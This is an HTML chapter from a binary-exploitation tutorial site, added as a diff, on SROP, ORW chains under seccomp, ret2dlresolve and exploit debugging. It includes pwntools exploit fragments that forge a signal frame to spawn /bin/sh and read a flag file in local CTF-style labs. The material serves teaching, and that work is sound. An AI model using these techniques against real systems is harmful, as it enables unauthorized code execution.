@@ -1,0 +1,258 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="description" content="Forge signal frames when gadgets are scarce and use ORW when execve is unavailable.">
+  <meta name="generator" content="site/build.py">
+  <title>SROP &amp; seccomp · Pwnology</title>
+  <script>
+    (() => {
+      try {
+        const saved = localStorage.getItem('pwn-theme');
+        const theme = saved || (matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light');
+        document.documentElement.dataset.theme = theme;
+      } catch { document.documentElement.dataset.theme = 'light'; }
+    })();
+  </script>
+  <link rel="stylesheet" href="assets/style.css">
+  <script defer src="assets/site.js"></script>
+</head>
+<body>
+  <a class="skip-link" href="#content">Skip to content</a>
+  <header class="topbar">
+    <a class="brand" href="index.html" aria-label="Pwnology home">
+      <span class="brand-mark" aria-hidden="true">&lt;*&gt;</span>
+      <span>pwn<span class="brand-accent">ology</span></span>
+    </a>
+    <span class="offline-badge"><span aria-hidden="true"></span> Offline-ready</span>
+    <button class="theme-toggle" type="button" aria-label="Switch to dark theme" aria-pressed="false" title="Toggle color theme">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><path d="M20.2 15.3A8.5 8.5 0 0 1 8.7 3.8 8.5 8.5 0 1 0 20.2 15.3Z"/></svg>
+      <span class="theme-label">Dark</span>
+    </button>
+    <button class="nav-toggle" type="button" aria-controls="sidebar" aria-expanded="false">Browse</button>
+  </header>
+  <div class="shell">
+    <aside class="sidebar" id="sidebar" aria-label="Tutorial navigation">
+      <label class="nav-filter-label" for="nav-filter">Find a page</label>
+      <input class="nav-filter" id="nav-filter" type="search" placeholder="Filter topics…" autocomplete="off">
+      <nav><section class="nav-group"><h2>Start here</h2><a class="nav-link" href="index.html"><span>Pwnology</span></a></section><section class="nav-group"><h2>Chapters</h2><a class="nav-link" href="foundations.html"><span>Binary foundations</span></a><a class="nav-link" href="stack.html"><span>Stack corruption &amp; ROP</span></a><a class="nav-link" href="format-string.html"><span>Format strings</span></a><a class="nav-link" href="heap.html"><span>Heap exploitation</span></a><a class="nav-link active" href="advanced.html" aria-current="page"><span>SROP &amp; seccomp</span></a></section><section class="nav-group"><h2>Practice</h2><a class="nav-link" href="workshop.html"><span>Interactive workshop</span></a></section><section class="nav-group"><h2>Field guides</h2><a class="nav-link" href="tips-tricks.html"><span>Practical tips &amp; tricks</span></a><a class="nav-link" href="x86-on-arm.html"><span>x86 pwn on ARM Linux</span></a></section><section class="nav-group"><h2>Reference</h2><a class="nav-link" href="pwntools.html"><span>Pwntools cheatsheet</span></a><a class="nav-link" href="pwndbg.html"><span>Pwndbg cheatsheet</span></a></section></nav>
+      <div class="sidebar-note"><strong>Learn by doing.</strong><br>Seven local labs. Every exploit asserted.</div>
+    </aside>
+    <main class="content" id="content">
+      <div class="page-meta">
+        <span>Chapter 5</span>
+        <a class="markdown-source" href="https://github.com/gr4phite/pwnology/blob/main/docs/05-advanced.md">View Markdown <span aria-hidden="true">↗</span></a>
+      </div>
+      <header class="page-header">
+        <h1>SROP &amp; seccomp</h1>
+        <p>Forge signal frames when gadgets are scarce and use ORW when execve is unavailable.</p>
+      </header>
+      <article class="markdown-body">
+<p>This chapter adds two practical extensions of ROP: SROP for a syscall-only binary and ORW for seccomp. They follow the same rule as earlier chapters: identify the available registers/gadgets, then build the required machine state.</p>
+<h2 id="51-srop-let-the-kernel-restore-every-register">5.1 SROP: let the kernel restore every register<a class="headerlink" href="#51-srop-let-the-kernel-restore-every-register" title="Permanent link">&para;</a></h2>
+<p>A normal ROP chain needs gadgets to set each argument. <strong>Sigreturn-oriented programming</strong> instead invokes the <code>rt_sigreturn</code> syscall with a forged signal frame on the stack. The kernel restores registers from that frame, including <code>RIP</code>, <code>RSP</code>, <code>RAX</code>, and argument registers.</p>
+<p>On x86-64 Linux:</p>
+<div class="highlight"><pre><span></span><code>rt_sigreturn syscall number = 15
+</code></pre></div>
+
+<p>The usual chain is:</p>
+<ol>
+<li>Control saved RIP and know a <code>syscall</code> gadget.</li>
+<li>Make <code>RAX = 15</code>.</li>
+<li>Execute <code>syscall</code> with a <code>SigreturnFrame</code> at <code>RSP</code>.</li>
+<li>Set the restored <code>RIP</code> to another <code>syscall</code> gadget and registers to <code>execve</code>, ORW, or another syscall.</li>
+</ol>
+<p>Pwntools constructs the architecture-specific frame:</p>
+<div class="highlight"><pre><span></span><code><span class="n">frame</span> <span class="o">=</span> <span class="n">SigreturnFrame</span><span class="p">()</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rax</span> <span class="o">=</span> <span class="n">constants</span><span class="o">.</span><span class="n">SYS_execve</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rdi</span> <span class="o">=</span> <span class="n">bin_sh</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rsi</span> <span class="o">=</span> <span class="mi">0</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rdx</span> <span class="o">=</span> <span class="mi">0</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rip</span> <span class="o">=</span> <span class="n">syscall</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rsp</span> <span class="o">=</span> <span class="n">valid_stack</span>
+</code></pre></div>
+
+<h3 id="why-the-lab-uses-a-second-read">Why the lab uses a second read<a class="headerlink" href="#why-the-lab-uses-a-second-read" title="Permanent link">&para;</a></h3>
+<p><code>labs/src/srop.S</code> is a tiny static binary with these guaranteed gadgets:</p>
+<div class="highlight"><pre><span></span><code><span class="nl">pop_rax_ret:</span><span class="w">  </span><span class="nf">pop</span><span class="w"> </span><span class="no">rax</span><span class="w"> </span><span class="c1">; ret</span>
+<span class="nl">syscall_ret:</span><span class="w">  </span><span class="nf">syscall</span><span class="w"> </span><span class="c1">; ret</span>
+</code></pre></div>
+
+<p>Its vulnerable <code>read</code> leaves:</p>
+<div class="highlight"><pre><span></span><code>RDI = 0, RSI = stack buffer, RDX = 0x400, RAX = number of bytes read
+</code></pre></div>
+
+<p>The chain is:</p>
+<div class="highlight"><pre><span></span><code><span class="n">payload</span> <span class="o">=</span> <span class="n">flat</span><span class="p">({</span>
+    <span class="mh">0x80</span><span class="p">:</span> <span class="p">[</span>
+        <span class="n">pop_rax</span><span class="p">,</span>
+        <span class="mi">0</span><span class="p">,</span>          <span class="c1"># SYS_read</span>
+        <span class="n">syscall</span><span class="p">,</span>    <span class="c1"># read(0, old RSI, old RDX)</span>
+        <span class="n">syscall</span><span class="p">,</span>    <span class="c1"># After read returns 15, invoke rt_sigreturn.</span>
+        <span class="nb">bytes</span><span class="p">(</span><span class="n">frame</span><span class="p">),</span>
+    <span class="p">]</span>
+<span class="p">})</span>
+</code></pre></div>
+
+<p>The first <code>syscall</code> performs another read. Sending exactly 15 bytes makes it return <code>RAX=15</code>; the gadget's <code>ret</code> enters the second <code>syscall</code>, and the frame begins at the current <code>RSP</code>.</p>
+<p>The frame sets:</p>
+<div class="highlight"><pre><span></span><code><span class="n">frame</span><span class="o">.</span><span class="n">rax</span> <span class="o">=</span> <span class="n">constants</span><span class="o">.</span><span class="n">SYS_execve</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rdi</span> <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">binsh</span>  <span class="c1"># &#39;/bin/sh&#39; is stored in the binary.</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rsi</span> <span class="o">=</span> <span class="mi">0</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rdx</span> <span class="o">=</span> <span class="mi">0</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rip</span> <span class="o">=</span> <span class="n">syscall</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rsp</span> <span class="o">=</span> <span class="mi">0</span>              <span class="c1"># Successful execve never returns to this stack.</span>
+</code></pre></div>
+
+<p>Run the complete exploit:</p>
+<div class="highlight"><pre><span></span><code>python3<span class="w"> </span>labs/exploits/srop.py
+</code></pre></div>
+
+<p>It prints <code>SROP_OK</code> through the resulting shell. The 0.2-second delay between the initial payload and the 15-byte write keeps two reads distinct for this pipe-based lab.</p>
+<h3 id="when-srop-is-useful">When SROP is useful<a class="headerlink" href="#when-srop-is-useful" title="Permanent link">&para;</a></h3>
+<ul>
+<li>Very few gadgets exist.</li>
+<li>A <code>syscall; ret</code> gadget is available.</li>
+<li>You can set <code>RAX=15</code>, often through a controlled read length.</li>
+<li>You can place roughly one frame of controlled data at the current stack pointer.</li>
+</ul>
+<p>If a seccomp filter blocks <code>rt_sigreturn</code> or the final syscall, the chain fails regardless of frame correctness.</p>
+<h2 id="52-orw-read-the-flag-when-execve-is-blocked">5.2 ORW: read the flag when execve is blocked<a class="headerlink" href="#52-orw-read-the-flag-when-execve-is-blocked" title="Permanent link">&para;</a></h2>
+<p>CTF seccomp policies often allow only <code>open</code>, <code>read</code>, and <code>write</code> (or their variants). Instead of spawning a shell:</p>
+<div class="highlight"><pre><span></span><code>fd = open(&#39;./flag&#39;, O_RDONLY)
+n  = read(fd, buffer, 0x100)
+write(1, buffer, n)
+</code></pre></div>
+
+<p>This is called <strong>ORW</strong> (open/read/write). On x86-64, each syscall uses:</p>
+<table>
+<thead>
+<tr>
+<th>Syscall</th>
+<th style="text-align: right;">RAX</th>
+<th>RDI</th>
+<th>RSI</th>
+<th>RDX</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>open(path, flags, mode)</code></td>
+<td style="text-align: right;">2</td>
+<td>path pointer</td>
+<td>0 (<code>O_RDONLY</code>)</td>
+<td>0</td>
+</tr>
+<tr>
+<td><code>read(fd, buf, count)</code></td>
+<td style="text-align: right;">0</td>
+<td>returned fd</td>
+<td>writable buffer</td>
+<td>count</td>
+</tr>
+<tr>
+<td><code>write(fd, buf, count)</code></td>
+<td style="text-align: right;">1</td>
+<td>1 for stdout</td>
+<td>buffer</td>
+<td>count</td>
+</tr>
+</tbody>
+</table>
+<p>A direct ROP version calls libc functions instead:</p>
+<div class="highlight"><pre><span></span><code><span class="n">rop</span><span class="o">.</span><span class="n">call</span><span class="p">(</span><span class="s1">&#39;open&#39;</span><span class="p">,</span> <span class="p">[</span><span class="n">path</span><span class="p">,</span> <span class="mi">0</span><span class="p">])</span>
+<span class="c1"># If open&#39;s return value cannot be moved into RDI, assume a deterministic fd</span>
+<span class="c1"># only when the process model proves it; otherwise use a suitable gadget.</span>
+<span class="n">rop</span><span class="o">.</span><span class="n">call</span><span class="p">(</span><span class="s1">&#39;read&#39;</span><span class="p">,</span> <span class="p">[</span><span class="mi">3</span><span class="p">,</span> <span class="n">writable_buf</span><span class="p">,</span> <span class="mh">0x100</span><span class="p">])</span>
+<span class="n">rop</span><span class="o">.</span><span class="n">call</span><span class="p">(</span><span class="s1">&#39;write&#39;</span><span class="p">,</span> <span class="p">[</span><span class="mi">1</span><span class="p">,</span> <span class="n">writable_buf</span><span class="p">,</span> <span class="mh">0x100</span><span class="p">])</span>
+</code></pre></div>
+
+<p>File descriptor 3 is a common CTF assumption when only 0/1/2 are open, but sockets and service wrappers may change it. Prefer a gadget that moves <code>RAX</code> to <code>RDI</code>, or verify the descriptor model.</p>
+<p>A syscall-chain version needs gadgets for <code>RAX</code>, <code>RDI</code>, <code>RSI</code>, and <code>RDX</code>. If gadgets are scarce, SROP can perform each syscall with a new frame, provided you can continue controlling execution and stack contents.</p>
+<p>Shellcraft can generate syscall assembly when an execution primitive exists:</p>
+<div class="highlight"><pre><span></span><code><span class="n">context</span><span class="o">.</span><span class="n">arch</span> <span class="o">=</span> <span class="s1">&#39;amd64&#39;</span>
+<span class="n">code</span> <span class="o">=</span> <span class="n">asm</span><span class="p">(</span><span class="n">shellcraft</span><span class="o">.</span><span class="n">open</span><span class="p">(</span><span class="s1">&#39;./flag&#39;</span><span class="p">)</span> <span class="o">+</span> <span class="n">shellcraft</span><span class="o">.</span><span class="n">read</span><span class="p">(</span><span class="s1">&#39;rax&#39;</span><span class="p">,</span> <span class="s1">&#39;rsp&#39;</span><span class="p">,</span> <span class="mh">0x100</span><span class="p">)</span> <span class="o">+</span>
+           <span class="n">shellcraft</span><span class="o">.</span><span class="n">write</span><span class="p">(</span><span class="mi">1</span><span class="p">,</span> <span class="s1">&#39;rsp&#39;</span><span class="p">,</span> <span class="mh">0x100</span><span class="p">))</span>
+</code></pre></div>
+
+<p>That generates machine code, not a ROP chain. Use it for shellcode or as a reference for register setup; do not send it to an NX stack and expect execution.</p>
+<p>Inspect the actual policy:</p>
+<div class="highlight"><pre><span></span><code>seccomp-tools<span class="w"> </span>dump<span class="w"> </span>./challenge
+</code></pre></div>
+
+<p>If <code>open</code> is blocked but <code>openat</code> is allowed, use <code>openat(AT_FDCWD, path, flags, mode)</code>, which takes its directory fd in <code>RDI</code> and shifts the remaining arguments. If the policy allows only pre-opened descriptors, look for an inherited flag fd instead.</p>
+<h2 id="53-ret2dlresolve-and-dynelf-know-their-purpose">5.3 Ret2dlresolve and DynELF: know their purpose<a class="headerlink" href="#53-ret2dlresolve-and-dynelf-know-their-purpose" title="Permanent link">&para;</a></h2>
+<p>These are useful when normal libc knowledge is missing:</p>
+<ul>
+<li><strong>ret2dlresolve</strong> constructs fake dynamic-linker structures and asks the existing resolver path to resolve a symbol such as <code>system</code>. Pwntools provides <code>Ret2dlresolvePayload</code> and <code>ROP.ret2dlresolve</code>. It requires a compatible dynamic binary, enough controlled data, and suitable relocation/resolver conditions; full RELRO/BIND_NOW and version changes matter.</li>
+<li><strong>DynELF</strong> uses a repeated arbitrary-read primitive to discover ELF metadata and resolve symbols without a supplied libc file. Pwntools provides <code>DynELF</code>; the leak callback must return exact bytes for an address and keep the target alive across queries.</li>
+</ul>
+<p>Do not reach for either before checking for a simpler GOT leak, supplied libc, direct <code>win</code>, or arbitrary write. They solve specific address-resolution problems, not the initial memory corruption.</p>
+<h2 id="54-reliability-checklist">5.4 Reliability checklist<a class="headerlink" href="#54-reliability-checklist" title="Permanent link">&para;</a></h2>
+<p>Before blaming an exploit technique, verify each transition:</p>
+<table>
+<thead>
+<tr>
+<th>Question</th>
+<th>Evidence</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Did saved RIP reach the first gadget?</td>
+<td>pwndbg <code>x/i $rip</code>, stack words at <code>RSP</code></td>
+</tr>
+<tr>
+<td>Did every argument register get the intended value?</td>
+<td><code>info registers rdi rsi rdx rax</code> at the call/syscall</td>
+</tr>
+<tr>
+<td>Is the stack aligned at libc calls?</td>
+<td><code>RSP</code> alignment; test a single <code>ret</code> gadget</td>
+</tr>
+<tr>
+<td>Are PIE/libc/heap bases derived from the current run?</td>
+<td><code>vmmap</code>, <code>piebase</code>, leaked-symbol subtraction</td>
+</tr>
+<tr>
+<td>Is the input read splitting/coalescing as expected?</td>
+<td><code>LOG_LEVEL=debug</code>; add prompts or controlled staging</td>
+</tr>
+<tr>
+<td>Does the remote runtime match?</td>
+<td>Exact libc/loader, glibc version, service wrapper</td>
+</tr>
+<tr>
+<td>Is the final syscall allowed?</td>
+<td><code>seccomp-tools dump</code>, syscall catchpoint</td>
+</tr>
+<tr>
+<td>Does the shell/flag output actually prove success?</td>
+<td>Assert a unique marker or read expected content</td>
+</tr>
+</tbody>
+</table>
+<p>A strong exploit is a sequence of verified states. Build it one stage at a time and keep the smallest test that proves each primitive.</p></article>
+      <nav class="pager" aria-label="Adjacent pages"><a class="pager-link previous" href="heap.html"><span>Previous</span><strong>Heap exploitation</strong></a><a class="pager-link next" href="workshop.html"><span>Next</span><strong>Interactive workshop</strong></a></nav>
+      <footer class="page-footer">Authorized labs only · Linux x86-64 · Built as static HTML</footer>
+    </main>
+    <aside class="page-toc" aria-label="On this page">
+      <p>On this page</p>
+      <div class="toc">
+<ul>
+<li><a href="#51-srop-let-the-kernel-restore-every-register">5.1 SROP: let the kernel restore every register</a><ul>
+<li><a href="#why-the-lab-uses-a-second-read">Why the lab uses a second read</a></li>
+<li><a href="#when-srop-is-useful">When SROP is useful</a></li>
+</ul>
+</li>
+<li><a href="#52-orw-read-the-flag-when-execve-is-blocked">5.2 ORW: read the flag when execve is blocked</a></li>
+<li><a href="#53-ret2dlresolve-and-dynelf-know-their-purpose">5.3 Ret2dlresolve and DynELF: know their purpose</a></li>
+<li><a href="#54-reliability-checklist">5.4 Reliability checklist</a></li>
+</ul>
+</div>
+
+    </aside>
+  </div>
+</body>
+</html>
